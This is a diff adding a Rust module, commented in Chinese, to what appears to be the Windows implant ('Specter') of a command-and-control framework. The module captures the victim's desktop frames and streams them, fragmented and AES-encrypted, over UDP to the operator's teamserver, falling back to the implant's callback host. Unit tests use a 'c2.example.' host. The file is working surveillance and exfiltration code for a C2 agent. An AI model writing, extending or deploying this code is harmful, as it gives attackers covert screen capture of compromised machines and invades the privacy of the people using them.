@@ -1,0 +1,484 @@
+//! SmartLink 屏幕 UDP 发端（Specter / Windows）。
+//!
+//! 职责边界：
+//! - [`crate::screen::stream`] 只负责把桌面采集成 `ScreenFrame`；
+//! - [`super::screen_bridge`] 决定「什么时候推」；
+//! - 本模块负责「怎么推」：把裸帧载荷交给 [`ScreenChannel`] 分片、加密、
+//!   排队，再用 UDP 发出去，同时回收 NACK / 关键帧请求 / 保活计时等事件。
+//!
+//! 为什么用 `std::net::UdpSocket` 而不是 tokio 的 UDP：Specter 主循环跑在
+//! `current_thread` 运行时上，整个 agent 只有一个线程。推流期间每 33 ms
+//! 切片调用一次 [`ScreenUdpTransport::pump`]，把 socket 设为非阻塞后内联
+//! drain 即可，不需要额外任务，也就不需要 `tokio::spawn`（在 current_thread
+//! 上反而会引出「后台任务永远排不上」的假死）。
+//!
+//! 关键纪律：本模块**永不**调用 [`ScreenChannel::reset`]。发端一旦把帧序号
+//! 打回 0，AES-256-CTR 的 nonce 就会和上一轮重合，等价于把明文直接送上网。
+//! 对端判死也只能保持会话、记日志、等回调通道恢复。
+
+use std::io::ErrorKind;
+use std::net::{SocketAddr, ToSocketAddrs, UdpSocket};
+
+use red_cell_common::screen::channel::{ChannelAction, ChannelStats, ScreenChannel};
+use red_cell_common::screen::transport::{SCREEN_UDP_RECV_BUFFER_LEN, ScreenClock, poll_cycle};
+use tracing::{debug, info, warn};
+
+use crate::config::SpecterConfig;
+
+/// 屏幕 UDP 监听端口缺省值，与 teamserver 的 `DEFAULT_SCREEN_UDP_PORT` 对齐。
+///
+/// agent 不依赖 teamserver crate，无法直接引用那个常量，所以这里单独定义
+/// 一份；两处不一致会被验收脚本的端口断言抓到。
+const SCREEN_UDP_DEFAULT_PORT: u16 = 2601;
+
+/// 发端本机绑定地址：任意网卡、由系统分配临时端口。
+///
+/// 发端不需要固定端口——teamserver 用 `recv_from` 记下的源地址回包，
+/// 让操作系统挑一个空闲端口最省事，也避免和本机其他服务抢端口。
+const SCREEN_UDP_BIND_ADDR: &str = "0.0.0.0:0";
+
+/// 2590 启动载荷里「仅端口」形态的长度：动作 1 字节 + 端口 2 字节。
+const SCREEN_ENDPOINT_PORT_ONLY_LEN: usize = 3;
+
+/// 2590 启动载荷里主机名长度字段的偏移（动作 1 + 端口 2）。
+const SCREEN_ENDPOINT_HOST_LEN_OFFSET: usize = 3;
+
+/// 2590 启动载荷里主机名字节流的起始偏移（再跳过 1 字节长度字段）。
+const SCREEN_ENDPOINT_HOST_OFFSET: usize = 4;
+
+/// 屏幕 UDP 发端的全部运行状态。
+///
+/// 生命周期：2590 启动命令解析出 UDP 端点后由 [`Self::try_open`] 创建；
+/// 2590 停止命令、推流管道销毁或连续失败自动停流时整体 `drop`，
+/// 底下的 `UdpSocket` 随之关闭。
+pub(super) struct ScreenUdpTransport {
+    /// 已绑定到本机临时端口的非阻塞 UDP 套接字。
+    socket: UdpSocket,
+    /// teamserver 屏幕中转端地址；所有出站数据报都发到这里。
+    peer: SocketAddr,
+    /// 分片 / FEC / 重传 / 保活 / 重组共用状态机，与 teamserver 同一份实现。
+    channel: ScreenChannel,
+    /// 单调微秒时钟，通道内部所有时限比较都以它为基准。
+    clock: ScreenClock,
+    /// 对端请求过关键帧、但还没被推流循环消费掉。
+    keyframe_pending: bool,
+    /// 发送失败累计次数（发送队列满、内核 `WouldBlock` 都算），仅供排障。
+    send_failures: u64,
+}
+
+impl std::fmt::Debug for ScreenUdpTransport {
+    /// 手写 `Debug`：`ScreenChannel` 与 `UdpSocket` 的内部字段对日志没价值，
+    /// 只暴露排障真正会看的三个量。
+    fn fmt(&self, formatter: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        formatter
+            .debug_struct("ScreenUdpTransport")
+            .field("peer", &self.peer)
+            .field("keyframe_pending", &self.keyframe_pending)
+            .field("send_failures", &self.send_failures)
+            .finish_non_exhaustive()
+    }
+}
+
+impl ScreenUdpTransport {
+    /// 尝试建立 UDP 发端，失败返回 `None`。
+    ///
+    /// 主机名解析优先级（高 → 低）：
+    /// 1. 2590 启动载荷自带的主机名；
+    /// 2. 配置里的 `screen_udp_host`（编译期环境变量 / 命令行）；
+    /// 3. 回调 URL 的主机名。
+    ///
+    /// 端口以载荷为准；载荷没给端口时用配置端口，配置也没给就用 2601。
+    ///
+    /// 任何一步失败都只打警告并返回 `None`：UDP 是加速通道，不是可用性前提。
+    /// 退回 TCP 回调虽然多几十毫秒，但推流不会中断。
+    pub(super) fn try_open(
+        agent_id: u32,
+        session_key: &[u8; 32],
+        config: &SpecterConfig,
+        endpoint: (Option<String>, u16),
+    ) -> Option<Self> {
+        // 第一步：定主机名。载荷里的值即使只有空白也当没给。
+        let (payload_host, payload_port) = endpoint;
+        let host = match payload_host.map(|host| host.trim().to_string()) {
+            Some(host) if !host.is_empty() => host,
+            _ => match config
+                .screen_udp_host
+                .as_deref()
+                .map(str::trim)
+                .filter(|host| !host.is_empty())
+            {
+                Some(host) => host.to_string(),
+                None => match host_from_url(&config.callback_url) {
+                    Some(host) => host,
+                    None => {
+                        warn!(
+                            url = %config.callback_url,
+                            "无法从回调 URL 解析出屏幕 UDP 主机名，跳过 UDP"
+                        );
+                        return None;
+                    }
+                },
+            },
+        };
+
+        // 第二步：定端口。载荷解析器已经拒绝 0，这里再兜一层防止配置写 0。
+        let port = if payload_port != 0 {
+            payload_port
+        } else if config.screen_udp_port != 0 {
+            config.screen_udp_port
+        } else {
+            SCREEN_UDP_DEFAULT_PORT
+        };
+
+        // 第三步：解析地址。只取第一个结果：屏幕中转端是单点，不需要多路。
+        let peer = match (host.as_str(), port).to_socket_addrs() {
+            Ok(mut addresses) => match addresses.next() {
+                Some(address) => address,
+                None => {
+                    warn!(%host, port, "屏幕 UDP 主机名没有解析出任何地址，跳过 UDP");
+                    return None;
+                }
+            },
+            Err(error) => {
+                warn!(%error, %host, port, "屏幕 UDP 地址解析失败，跳过 UDP");
+                return None;
+            }
+        };
+
+        // 第四步：建非阻塞套接字。阻塞套接字会让单线程主循环卡死在这里。
+        let socket = match UdpSocket::bind(SCREEN_UDP_BIND_ADDR) {
+            Ok(socket) => socket,
+            Err(error) => {
+                warn!(%error, "屏幕 UDP 套接字创建失败，退回 TCP 回调发送");
+                return None;
+            }
+        };
+        if let Err(error) = socket.set_nonblocking(true) {
+            warn!(%error, "屏幕 UDP 套接字无法设为非阻塞，退回 TCP 回调发送");
+            return None;
+        }
+
+        // 第五步：建通道状态机。会话密钥必须与 teamserver 侧完全一致，
+        // 否则 `ScreenKey::derive` 产出的两把钥匙对不上，所有包都会被判坏包。
+        let clock = ScreenClock::new();
+        let channel = match ScreenChannel::new(agent_id, session_key, clock.now_us()) {
+            Ok(channel) => channel,
+            Err(error) => {
+                warn!(%error, "屏幕 UDP 通道初始化失败，退回 TCP 回调发送");
+                return None;
+            }
+        };
+
+        info!(peer = %peer, %host, port, "屏幕 UDP 传输已就绪");
+        Some(Self { socket, peer, channel, clock, keyframe_pending: false, send_failures: 0 })
+    }
+
+    /// 推进一拍：收包 → 跑状态机 → 发包 → 处理事件。
+    ///
+    /// 每 33 ms 推流切片调用一次，且必须**无条件**调用：即使这一拍采集失败，
+    /// NACK、保活包和对端请求也要及时处理，否则对端会误判链路已断。
+    pub(super) fn pump(&mut self) {
+        let now_us = self.clock.now_us();
+        self.drain_incoming(now_us);
+
+        // 先 poll 再取发件箱：poll 会顺手生成 NACK / 保活包，必须同一拍带走。
+        let cycle = poll_cycle(&mut self.channel, now_us);
+        let peer = self.peer;
+        for datagram in &cycle.outgoing {
+            if let Err(error) = self.socket.send_to(datagram, peer) {
+                self.note_send_failure(&error, datagram.len());
+            }
+        }
+        self.handle_actions(cycle.actions);
+    }
+
+    /// 把一帧裸载荷交给通道分片发送，返回是否成功入队。
+    ///
+    /// 失败只丢这一帧：接收端会按序号缺口触发 NACK / 关键帧请求，
+    /// 下一帧 IDR 就能恢复画面，不需要停流。
+    pub(super) fn send_video_frame(&mut self, payload: &[u8], is_idr: bool) -> bool {
+        let now_us = self.clock.now_us();
+        if let Err(error) = self.channel.send_frame(payload, is_idr, now_us) {
+            // 走到这里只有两种可能：发件箱还没被内核收走（背压），
+            // 或者单帧分片数超过 u16（1200 字节一片，需要 ≈78 MB 的帧）。
+            warn!(
+                %error,
+                bytes = payload.len(),
+                is_idr,
+                "屏幕 UDP 帧入队失败（发送队列满或分片溢出）"
+            );
+            self.send_failures = self.send_failures.saturating_add(1);
+            return false;
+        }
+
+        // 立刻冲刷：UDP 没有连接建立成本，压到下一拍只会平白多 33 ms 延迟。
+        let peer = self.peer;
+        for datagram in self.channel.poll_outgoing() {
+            if let Err(error) = self.socket.send_to(&datagram, peer) {
+                self.note_send_failure(&error, datagram.len());
+            }
+        }
+        true
+    }
+
+    /// 取走「对端请求关键帧」标志；返回 `true` 表示下一拍要强制 IDR。
+    pub(super) fn take_keyframe_request(&mut self) -> bool {
+        let pending = self.keyframe_pending;
+        self.keyframe_pending = false;
+        pending
+    }
+
+    /// 当前通道统计快照，停流时打一条汇总日志用。
+    pub(super) fn stats(&self) -> ChannelStats {
+        self.channel.stats()
+    }
+
+    /// 发送失败累计次数，停流日志用。
+    pub(super) fn send_failures(&self) -> u64 {
+        self.send_failures
+    }
+
+    /// 把内核里已到达的数据报全部取走，交给通道状态机。
+    ///
+    /// 不做源地址过滤：teamserver 可能位于 NAT 或反向代理后面，回包源端口
+    /// 不一定等于我方的发送目标。真正的鉴别交给通道层的会话密钥与
+    /// agent_id 校验，坏包由 `datagrams_rejected` 计数过滤掉。
+    fn drain_incoming(&mut self, now_us: u64) {
+        // 缓冲区按 UDP 数据报上限开，多出来的字节会被内核截断并记丢弃。
+        let mut buffer = [0u8; SCREEN_UDP_RECV_BUFFER_LEN];
+        loop {
+            match self.socket.recv_from(&mut buffer) {
+                Ok((length, _source)) => {
+                    let actions = self.channel.on_datagram(&buffer[..length], now_us);
+                    self.handle_actions(actions);
+                }
+                // 非阻塞套接字取空后返回 `WouldBlock`，代表这一拍收完了。
+                Err(error) if error.kind() == ErrorKind::WouldBlock => break,
+                Err(error) => {
+                    // 单次接收失败不该停流：下一拍还会重试。
+                    warn!(%error, "屏幕 UDP 接收失败");
+                    break;
+                }
+            }
+        }
+    }
+
+    /// 统一处理通道事件。
+    ///
+    /// 这里刻意不做「出错就重建通道」：重建会把帧序号打回 0，
+    /// AES-256-CTR 的 nonce 随之复用，等于把画面明文送上网。
+    fn handle_actions(&mut self, actions: Vec<ChannelAction>) {
+        for action in actions {
+            match action {
+                ChannelAction::IdrRequested { suggested_seq } => {
+                    self.keyframe_pending = true;
+                    debug!(suggested_seq, "对端请求关键帧，下一拍强制 IDR");
+                }
+                ChannelAction::PeerDead => {
+                    // 严禁 `reset`：见模块文档的 nonce 纪律。
+                    warn!("屏幕 UDP 对端已静默超时；保持会话，等待回调通道恢复");
+                }
+                ChannelAction::ProtocolError { error } => {
+                    // 通道层已判定可恢复，记一条就够，不打断推流。
+                    warn!(%error, "屏幕 UDP 协议层错误（可恢复）");
+                }
+                ChannelAction::Frame { frame_seq, is_idr, bytes } => {
+                    // 发端只发不收：能走到这里是本机自己发出的帧被回环回来，
+                    // 直接忽略即可，不要误当成需要解码的画面。
+                    debug!(frame_seq, is_idr, bytes = bytes.len(), "忽略回环交付的屏幕帧");
+                }
+                ChannelAction::FrameDropped { frame_seq, missing } => {
+                    // 重组窗口（200 ms）内没凑齐分片。接收端会靠下一帧 IDR 恢复，
+                    // 这里只记录，不停流。
+                    warn!(frame_seq, missing, "屏幕 UDP 帧在重组窗口内未还原");
+                }
+            }
+        }
+    }
+
+    /// 记一次发送失败。
+    ///
+    /// `WouldBlock` 不刷日志：它只表示内核发送队列暂时满，是正常背压，
+    /// 每 33 ms 打一条会把日志冲垮。
+    fn note_send_failure(&mut self, error: &std::io::Error, bytes: usize) {
+        if error.kind() != ErrorKind::WouldBlock {
+            warn!(%error, bytes, "屏幕 UDP 数据报发送失败");
+        }
+        self.send_failures = self.send_failures.saturating_add(1);
+    }
+}
+
+/// 解析 2590 启动载荷里的 UDP 端点。
+///
+/// 载荷布局（与 master 的 `buildScreenStreamPayload` 一致）：
+/// ```text
+/// [0]      动作字节，1 = 启动
+/// [1..3]   端口，大端 u16
+/// [3]      主机名长度（可选字段）
+/// [4..]    主机名字节流（UTF-8）
+/// ```
+///
+/// 返回 `(主机名, 端口)`；`None` 表示载荷不足以给出端点。
+/// 主机名缺失或越界时仍返回端口，交给调用方回落到配置 / 回调 URL。
+pub(super) fn parse_screen_endpoint(payload: &[u8]) -> Option<(Option<String>, u16)> {
+    // 少于「动作 + 端口」三字节，等于没给端口。
+    if payload.len() < SCREEN_ENDPOINT_PORT_ONLY_LEN {
+        return None;
+    }
+    let port = u16::from_be_bytes([payload[1], payload[2]]);
+    if port == 0 {
+        // 端口 0 不是合法目标，宁可退回 TCP 也不发到黑洞。
+        return None;
+    }
+
+    // 恰好三字节：只有动作 + 端口。
+    if payload.len() == SCREEN_ENDPOINT_PORT_ONLY_LEN {
+        return Some((None, port));
+    }
+
+    let host_length = usize::from(payload[SCREEN_ENDPOINT_HOST_LEN_OFFSET]);
+    if host_length == 0 {
+        // 显式给了长度字段但长度为 0，等价于「不带主机名」。
+        return Some((None, port));
+    }
+
+    let host_start = SCREEN_ENDPOINT_HOST_OFFSET;
+    // `saturating_add` + 越界判断：恶意/截断载荷不能触发 panic。
+    let host_end = host_start.saturating_add(host_length);
+    if host_end > payload.len() {
+        return Some((None, port));
+    }
+
+    match std::str::from_utf8(&payload[host_start..host_end]) {
+        Ok(host) if !host.is_empty() => Some((Some(host.to_string()), port)),
+        Ok(_) => Some((None, port)),
+        // 非法 UTF-8 说明载荷已经不可信，整体放弃，别把半个主机名发出去。
+        Err(_) => None,
+    }
+}
+
+/// 从回调 URL 里取主机名（不含端口）。
+///
+/// 只做推流场景够用的最小解析：去 scheme、截路径/查询、按最后一个冒号切端口。
+/// 不能复用 `crate::transport::parse_url`——那个函数私有，而且对 IPv6
+/// 字面量没有特殊处理。
+fn host_from_url(url: &str) -> Option<String> {
+    let after_scheme = match url.split_once("://") {
+        Some((_, rest)) => rest,
+        None => url,
+    };
+    // 截掉路径、查询串和锚点，只留 authority 部分。
+    let authority = after_scheme.split(['/', '?', '#']).next().unwrap_or_default();
+    if authority.is_empty() {
+        return None;
+    }
+
+    // IPv6 字面量用方括号包着，原样保留方括号：
+    // `([::1], 2601)` 交给 `to_socket_addrs` 能正确解析成 socket 地址。
+    if let Some(rest) = authority.strip_prefix('[') {
+        let close = rest.find(']')?;
+        return Some(format!("[{}]", &rest[..close]));
+    }
+
+    match authority.rsplit_once(':') {
+        // 冒号后面全是数字才当作端口，否则整个 authority 都是非法的。
+        Some((host, port))
+            if !host.is_empty() && port.chars().all(|character| character.is_ascii_digit()) =>
+        {
+            Some(host.to_string())
+        }
+        Some(_) => None,
+        None => Some(authority.to_string()),
+    }
+}
+
+#[cfg(test)]
+#[allow(clippy::unwrap_used)]
+mod tests {
+    use super::*;
+
+    /// 测试用端口，取非零且非缺省值，避免「恰好等于 2601」蒙对。
+    const TEST_PORT: u16 = 2607;
+
+    /// 组装一个「动作 + 端口」的最小载荷。
+    fn port_only(port: u16) -> Vec<u8> {
+        let mut payload = vec![1u8];
+        payload.extend_from_slice(&port.to_be_bytes());
+        payload
+    }
+
+    #[test]
+    fn parse_endpoint_rejects_short_payload() {
+        assert!(parse_screen_endpoint(&[]).is_none());
+        assert!(parse_screen_endpoint(&[1]).is_none());
+        assert!(parse_screen_endpoint(&[1, 0x0A]).is_none());
+    }
+
+    #[test]
+    fn parse_endpoint_accepts_port_only() {
+        assert_eq!(parse_screen_endpoint(&port_only(TEST_PORT)), Some((None, TEST_PORT)));
+    }
+
+    #[test]
+    fn parse_endpoint_rejects_zero_port() {
+        assert!(parse_screen_endpoint(&port_only(0)).is_none());
+    }
+
+    #[test]
+    fn parse_endpoint_treats_zero_host_length_as_absent() {
+        let mut payload = port_only(TEST_PORT);
+        payload.push(0);
+        assert_eq!(parse_screen_endpoint(&payload), Some((None, TEST_PORT)));
+    }
+
+    #[test]
+    fn parse_endpoint_reads_host() {
+        let mut payload = port_only(TEST_PORT);
+        payload.push(11);
+        payload.extend_from_slice(b"c2.example.");
+        // 长度字段 11 与后面 11 字节恰好对齐，无需再截断。
+        assert_eq!(
+            parse_screen_endpoint(&payload),
+            Some((Some(String::from("c2.example.")), TEST_PORT))
+        );
+    }
+
+    #[test]
+    fn parse_endpoint_falls_back_to_port_when_host_truncated() {
+        let mut payload = port_only(TEST_PORT);
+        payload.push(9);
+        payload.extend_from_slice(b"abc");
+        // 声明 9 字节但只给了 3 字节，主机名作废，端口仍然有效。
+        assert_eq!(parse_screen_endpoint(&payload), Some((None, TEST_PORT)));
+    }
+
+    #[test]
+    fn parse_endpoint_rejects_invalid_utf8_host() {
+        let mut payload = port_only(TEST_PORT);
+        payload.push(2);
+        payload.extend_from_slice(&[0xFF, 0xFE]);
+        assert!(parse_screen_endpoint(&payload).is_none());
+    }
+
+    #[test]
+    fn host_from_url_strips_scheme_and_port() {
+        assert_eq!(host_from_url("https://127.0.0.1:40056/"), Some(String::from("127.0.0.1")));
+        assert_eq!(host_from_url("http://example.com/path?q=1"), Some(String::from("example.com")));
+        assert_eq!(host_from_url("example.com"), Some(String::from("example.com")));
+    }
+
+    #[test]
+    fn host_from_url_keeps_ipv6_brackets() {
+        assert_eq!(
+            host_from_url("https://[2001:db8::1]:2601/"),
+            Some(String::from("[2001:db8::1]"))
+        );
+        assert_eq!(host_from_url("[::1]:2601"), Some(String::from("[::1]")));
+    }
+
+    #[test]
+    fn host_from_url_rejects_non_numeric_port() {
+        assert_eq!(host_from_url("https://example.com:not-a-port/"), None);
+        assert_eq!(host_from_url(""), None);
+    }
+}
